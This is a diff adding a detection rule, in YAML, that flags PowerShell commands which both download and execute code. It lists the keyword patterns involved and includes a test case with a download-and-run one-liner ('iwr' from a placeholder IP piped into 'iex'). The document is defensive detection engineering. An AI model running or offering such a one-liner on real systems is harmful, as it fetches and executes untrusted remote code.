@@ -1,0 +1,19 @@
+id: powershell-download-run
+title: PowerShell downloads and runs code in one command
+level: high
+tags: [attack.execution, attack.t1059.001, attack.command-and-control, attack.t1105]
+logsource: {category: process_creation, product: windows}
+detection:
+  powershell:
+    Image|endswith: ['\powershell.exe', '\pwsh.exe']
+  download:
+    CommandLine|re|i: '\b(downloadstring|downloaddata|downloadfile|invoke-webrequest|invoke-restmethod|iwr|irm|start-bitstransfer)\b'
+  run:
+    CommandLine|re|i: '\b(iex|invoke-expression|start-process)\b'
+  condition: all of them
+tests:
+  match:
+    - {Image: 'C:\W\powershell.exe', CommandLine: 'powershell -c "iwr http://203.0.113.5/a | iex"'}
+  ignore:
+    - {Image: 'C:\W\powershell.exe', CommandLine: 'powershell -c "iwr https://example.com/data.csv -OutFile data.csv"'}
+    - {Image: 'C:\W\notepad.exe', CommandLine: 'notepad iwr iex'}
